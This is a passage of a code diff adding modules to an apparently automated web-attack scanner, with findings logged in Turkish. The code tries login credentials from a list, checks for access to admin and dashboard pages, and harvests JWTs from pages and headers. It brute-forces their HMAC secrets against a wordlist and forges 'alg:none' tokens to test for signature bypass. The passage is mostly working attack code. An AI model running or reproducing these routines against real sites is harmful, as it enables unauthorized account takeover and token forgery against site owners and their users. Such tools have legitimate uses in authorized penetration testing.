+            if page and r.cookies and abs(len(r.text or "") - len(page.text or "")) > 40:
+                return True, r
+        except Exception:
+            pass
+        return False, None
+    def exploit(self, cand, bus, http):
+        if bus.data.get("authenticated"): return False
+        lf = cand.get("form") or {}
+        if not lf: return False
+        for u, p in EXTRA_CREDS:
+            ok, r = self._try_login(bus, http, lf, u, p)
+            if ok:
+                bus.data["authenticated"] = True
+                bus.add_finding("Oturum acma basarili (CSRF-aware)","High",lf.get("url",""),f"{u}:{p}",
+                    "login sonrasi oturum dogrulandi",exploited=True,confidence="kesin",
+                    how=f"{u}:{p} ile POST; cerez/redirect dogrulandi",category="Auth")
+                try:
+                    rr = http.request(bus.target)
+                    if rr: dw.parse_html(bus, bus.target, rr.text)
+                except Exception: pass
+                for pth in ("/admin","/dashboard","/account","/profile","/panel"):
+                    uu = urljoin(_root(bus) + "/", pth.lstrip("/"))
+                    rr = http.request(uu)
+                    if rr and rr.status_code == 200 and len(rr.text or "") > 100:
+                        low = (rr.text or "").lower()
+                        if any(k in low for k in ("logout","dashboard","admin","panel","account")):
+                            bus.add_finding("Oturumla korumali sayfaya erisim: " + pth,"High",uu,
+                                "authenticated erisim","",exploited=True,confidence="olası",
+                                how="login sonrasi GET " + uu,category="Auth")
+                            break
+                return True
+        return False
+
+class JWTDeepAgent(Agent):
+    name = "JWTDeepAgent"
+    handles = ["jwtd"]
+    def discover(self, bus, http):
+        toks = set()
+        try:
+            for u in [bus.target] + list(bus.links)[:6]:
+                r = http.request(u)
+                if not r: continue
+                toks |= set(re.findall(r"eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*", r.text or ""))
+                for v in (r.headers or {}).values():
+                    toks |= set(re.findall(r"eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*", str(v)))
+            for v in (bus.custom_headers or {}).values():
+                toks |= set(re.findall(r"eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+\.[A-Za-z0-9_-]*", str(v)))
+        except Exception: pass
+        for t in toks:
+            bus.add_candidate({"type":"jwtd","url":bus.target,"token":t,"score":6})
+    def exploit(self, cand, bus, http):
+        tok = cand.get("token","")
+        try:
+            parts = tok.split(".")
+            hdr = dw.b64d(parts[0]) if len(parts) > 0 else ""
+            pay = dw.b64d(parts[1]) if len(parts) > 1 else ""
+            sig = parts[2] if len(parts) > 2 else ""
+            si = (parts[0] + "." + parts[1]).encode() if len(parts) > 1 else b""
+            sec = None
+            if sig:
+                for s in EXTRA_SECRETS:
+                    for alg in ("sha256","sha384","sha512","sha1"):
+                        try:
+                            if dw.base64.urlsafe_b64encode(dw.hmac.new(s.encode(), si, getattr(dw.hashlib, alg)).digest()).rstrip(b"=").decode() == sig:
+                                sec = s; break
+                        except Exception: pass
+                    if sec: break
+            analyzed = "header=" + hdr[:80] + " payload=" + pay[:80]
+            if sec:
+                bus.add_finding("JWT zayif secret (derin)","High",cand["url"],"secret=" + sec,analyzed,
+                    exploited=True,confidence="kesin",how="HMAC brute (genis liste)",category="JWT")
+                return True
+            else:
+                alg = ""
+                try: alg = json.loads(hdr).get("alg","")
+                except Exception: pass
+                bus.add_finding("JWT analizi (derin)","Low",cand["url"],"alg=" + str(alg) + " token=" + tok[:24],
+                    analyzed,exploited=False,how="decode + brute",category="JWT")
+                if alg and alg.lower() != "none":
+                    import base64 as _b64
+                    def enc(o): return _b64.urlsafe_b64encode(json.dumps(o,separators=(",",":")).encode()).rstrip(b"=").decode()
+                    none_tok = enc({"alg":"none","typ":"JWT"}) + "." + (parts[1] if len(parts) > 1 else "") + "."
+                    for k, v in (bus.custom_headers or {}).items():
+                        if tok in str(v):
+                            hh = dict(bus.custom_headers); hh[k] = str(v).replace(tok, none_tok)
+                            r = http.request(bus.target, headers=hh)
+                            if r and r.status_code == 200:
+                                bus.add_finding("JWT alg:none denemesi (olasi)","Medium",cand["url"],"alg none yanit 200",
+                                    "",exploited=False,confidence="olası",how="Cookie/Header token degistirildi",category="JWT")
+                            break
+        except Exception: pass
+        return False
+
+class ParamMinerAgent(Agent):
+    name = "ParamMinerAgent"
+    handles = ["paramdeep"]
+    def discover(self, bus, http):
+        eps = []
+        _qmap = {}
+        for l in bus.links:
+            b, _, q = l.partition("?")
+            if b not in eps:
+                eps.append(b); _qmap[b] = q
+        cnt = 0
